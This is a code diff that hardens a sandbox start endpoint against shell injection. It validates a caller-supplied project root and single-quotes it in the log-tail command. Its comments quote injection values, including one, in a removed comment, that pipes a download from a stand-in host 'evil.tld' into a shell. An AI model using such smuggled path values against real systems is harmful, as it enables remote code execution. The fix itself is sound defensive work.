@@ -21,6 +21,8 @@ const {
   connectSandbox,
   describeError,
   redact,
+  shellQuote,
+  safeAbsolutePath,
 } = require('./_shared');
 const { labelForPort } = require('./_detect');
 
@@ -47,19 +49,20 @@ module.exports = async function handler(req, res) {
   if (!command) return sendJson(res, 400, { error: 'A start command is required.' });
 
   /*
-   * `projectRoot` is caller-supplied and reaches a shell, so it gets the same
-   * treatment its sibling endpoints give `cwd` and `logPath`: a `startsWith('/')`
-   * gate, a `..` rejection, and single-quoting on the way into the command.
+   * `projectRoot` is caller-supplied and reaches shells below (the `cd`
+   * wrapper, the background redirect, and the log tail), so it must pass
+   * `safeAbsolutePath` (absolute, no `..`, no control characters) AND every
+   * interpolation must be single-quoted via `shellQuote`.
    *
-   * Without the quoting, `{"projectRoot":"/tmp; curl evil.tld/x|sh; cd /"}` is
-   * executed verbatim. The blast radius is the caller's own sandbox under their
-   * own key rather than this host — `exec.js` says as much about its own limits —
-   * but it was the one place in `api/sandbox/` where a caller string reached a
-   * shell unescaped, which is exactly the kind of inconsistency that gets copied.
+   * The tail command was previously built as `tail -c 4000 ${logPath}` with
+   * no quoting at all: a root like `/tmp/x; id; #` survived the old
+   * `startsWith('/')` gate and became real command structure. The blast
+   * radius is the caller's own sandbox under their own key rather than this
+   * host, but an orchestration command must never be constructible from a
+   * path string — that is the line `exec.js`'s intentional command runner
+   * does not cross. See `_shared.js` ("Shell-path safety").
    */
-  const rawRoot = typeof body.projectRoot === 'string' ? body.projectRoot : '';
-  const projectRoot =
-    rawRoot.startsWith('/') && !rawRoot.split(/[\\/]/).includes('..') ? rawRoot : PROJECT_ROOT;
+  const projectRoot = safeAbsolutePath(body.projectRoot, PROJECT_ROOT);
 
   const logs = [];
   const log = (stream, text) => {
@@ -124,7 +127,7 @@ module.exports = async function handler(req, res) {
 
     // Tail whatever the process has written so far.
     try {
-      const tail = await sandbox.commands.run(`tail -c 4000 ${logPath} 2>/dev/null || true`, {
+      const tail = await sandbox.commands.run(`tail -c 4000 ${shellQuote(logPath)} 2>/dev/null || true`, {
         timeoutMs: 10_000,
       });
       if (tail.stdout) log('stdout', tail.stdout);
@@ -145,10 +148,5 @@ module.exports = async function handler(req, res) {
     return sendJson(res, described.status, { error: described.error, logs });
   }
 };
-
-/** Single-quotes a string for POSIX sh. */
-function shellQuote(value) {
-  return `'${String(value).split("'").join(`'\\''`)}'`;
-}
 
 module.exports.COMMAND_TIMEOUT_MS = COMMAND_TIMEOUT_MS;
